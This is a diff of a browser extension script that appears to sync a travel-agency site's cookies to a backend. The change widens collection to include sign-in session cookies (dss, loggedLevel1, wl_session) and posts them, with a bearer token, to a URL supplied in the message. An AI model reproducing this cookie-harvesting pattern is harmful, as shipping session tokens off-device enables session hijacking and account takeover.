@@ -162,7 +162,11 @@ ext.runtime.onMessage.addListener((message, sender, sendResponse) => {
       const probe = { ua: String((typeof navigator !== "undefined" && navigator.userAgent) || ""), stores: storeCount,
         cookies: meta(byDomain, "domain").concat(meta(byUrl, "url"), meta(every.filter((c) => /e-agencias\.com$/.test(String(c.domain || ""))), "all"),
                                                   (Array.isArray(message.page) ? message.page : []).map((n) => ({ how: "page", n: String(n).slice(0, 64) }))) };
-      return { all: byDomain, probe };
+      // The cookies of the domain AND the ones the browser would send to the tab's own address, without repeats: Orion on an iPhone answers the domain question with 3 cookies (2026-11-01, Gisela's hand-over) and the
+      // address question with 18, the sign-in ones among them (dss, loggedLevel1, wl_session); Firefox answers both alike, so the union is the same there.
+      const seen = new Set();
+      const all = byDomain.concat(byUrl).filter((c) => { const key = [c.name, c.domain, c.path].join("|"); if (seen.has(key)) return false; seen.add(key); return true; });
+      return { all, probe };
     })
     .then(({ all, probe }) => ({ cookies: all.filter((c) => { const d = String(c.domain || "").replace(/^\./, ""); return host === d || host.endsWith("." + d); }), probe }))
     .then(({ cookies, probe }) => fetch(message.url, { method: "POST", headers: { Authorization: "Bearer " + message.token, "Content-Type": "application/json", "X-Voyage-Extension": String((ext.runtime.getManifest() || {}).version || "") },
